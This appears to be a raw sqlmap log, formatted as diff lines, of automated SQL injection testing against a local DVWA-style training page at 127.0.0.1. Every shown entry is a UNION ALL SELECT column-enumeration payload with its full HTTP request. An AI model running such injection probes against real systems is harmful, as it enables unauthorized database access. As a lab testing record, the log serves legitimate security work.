+GET /vulnerabilities/sqli/?id=1%29%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [PAYLOAD] 1) UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#75]:
+GET /vulnerabilities/sqli/?id=1%29%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [PAYLOAD] 1) UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#76]:
+GET /vulnerabilities/sqli/?id=1%29%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [PAYLOAD] 1) UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#77]:
+GET /vulnerabilities/sqli/?id=1%29%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [PAYLOAD] 1) UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#78]:
+GET /vulnerabilities/sqli/?id=1%29%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%2CNULL%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [INFO] testing 'Generic UNION query (random number) - 21 to 40 columns'
+[09:47:48] [PAYLOAD] -1851) UNION ALL SELECT 5157,5157,5157,5157,5157,5157,5157,5157,5157,5157,5157,5157,5157,5157,5157,5157,5157,5157,5157,5157,5157 FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#79]:
+GET /vulnerabilities/sqli/?id=-1851%29%20UNION%20ALL%20SELECT%205157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%2C5157%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [PAYLOAD] -6988) UNION ALL SELECT 4970,4970,4970,4970,4970,4970,4970,4970,4970,4970,4970,4970,4970,4970,4970,4970,4970,4970,4970,4970,4970,4970 FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#80]:
+GET /vulnerabilities/sqli/?id=-6988%29%20UNION%20ALL%20SELECT%204970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%2C4970%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [PAYLOAD] -5840) UNION ALL SELECT 3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559,3559 FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#81]:
+GET /vulnerabilities/sqli/?id=-5840%29%20UNION%20ALL%20SELECT%203559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%2C3559%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [PAYLOAD] -6079) UNION ALL SELECT 6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122,6122 FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#82]:
+GET /vulnerabilities/sqli/?id=-6079%29%20UNION%20ALL%20SELECT%206122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%2C6122%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [PAYLOAD] -2134) UNION ALL SELECT 2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435,2435 FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#83]:
+GET /vulnerabilities/sqli/?id=-2134%29%20UNION%20ALL%20SELECT%202435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%2C2435%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [PAYLOAD] -3879) UNION ALL SELECT 7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942,7942 FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#84]:
+GET /vulnerabilities/sqli/?id=-3879%29%20UNION%20ALL%20SELECT%207942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%2C7942%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [PAYLOAD] -3413) UNION ALL SELECT 8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904,8904 FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#85]:
+GET /vulnerabilities/sqli/?id=-3413%29%20UNION%20ALL%20SELECT%208904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%2C8904%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [PAYLOAD] -2036) UNION ALL SELECT 1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311,1311 FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#86]:
+GET /vulnerabilities/sqli/?id=-2036%29%20UNION%20ALL%20SELECT%201311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%2C1311%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:48] [PAYLOAD] -8941) UNION ALL SELECT 2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338,2338 FROM MSysAccessObjects%16
+[09:47:48] [TRAFFIC OUT] HTTP request [#87]:
+GET /vulnerabilities/sqli/?id=-8941%29%20UNION%20ALL%20SELECT%202338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%2C2338%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] -1787) UNION ALL SELECT 9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448,9448 FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#88]:
+GET /vulnerabilities/sqli/?id=-1787%29%20UNION%20ALL%20SELECT%209448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%2C9448%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] -2599) UNION ALL SELECT 9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396,9396 FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#89]:
+GET /vulnerabilities/sqli/?id=-2599%29%20UNION%20ALL%20SELECT%209396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%2C9396%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] -1860) UNION ALL SELECT 8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615,8615 FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#90]:
+GET /vulnerabilities/sqli/?id=-1860%29%20UNION%20ALL%20SELECT%208615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%2C8615%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] -6409) UNION ALL SELECT 9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009,9009 FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#91]:
+GET /vulnerabilities/sqli/?id=-6409%29%20UNION%20ALL%20SELECT%209009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%2C9009%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] -9083) UNION ALL SELECT 7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422,7422 FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#92]:
+GET /vulnerabilities/sqli/?id=-9083%29%20UNION%20ALL%20SELECT%207422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%2C7422%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] -2286) UNION ALL SELECT 9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421,9421 FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#93]:
+GET /vulnerabilities/sqli/?id=-2286%29%20UNION%20ALL%20SELECT%209421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%2C9421%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] -6384) UNION ALL SELECT 9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118,9118 FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#94]:
+GET /vulnerabilities/sqli/?id=-6384%29%20UNION%20ALL%20SELECT%209118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%2C9118%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] -7377) UNION ALL SELECT 5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943,5943 FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#95]:
+GET /vulnerabilities/sqli/?id=-7377%29%20UNION%20ALL%20SELECT%205943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%2C5943%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] -2919) UNION ALL SELECT 4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327,4327 FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#96]:
+GET /vulnerabilities/sqli/?id=-2919%29%20UNION%20ALL%20SELECT%204327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%2C4327%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] -4663) UNION ALL SELECT 3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155,3155 FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#97]:
+GET /vulnerabilities/sqli/?id=-4663%29%20UNION%20ALL%20SELECT%203155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%2C3155%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [PAYLOAD] -1699) UNION ALL SELECT 2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305,2305 FROM MSysAccessObjects%16
+[09:47:49] [TRAFFIC OUT] HTTP request [#98]:
+GET /vulnerabilities/sqli/?id=-1699%29%20UNION%20ALL%20SELECT%202305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%2C2305%20FROM%20MSysAccessObjects%16&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:49] [INFO] testing 'Generic UNION query (NULL) - 41 to 60 columns'
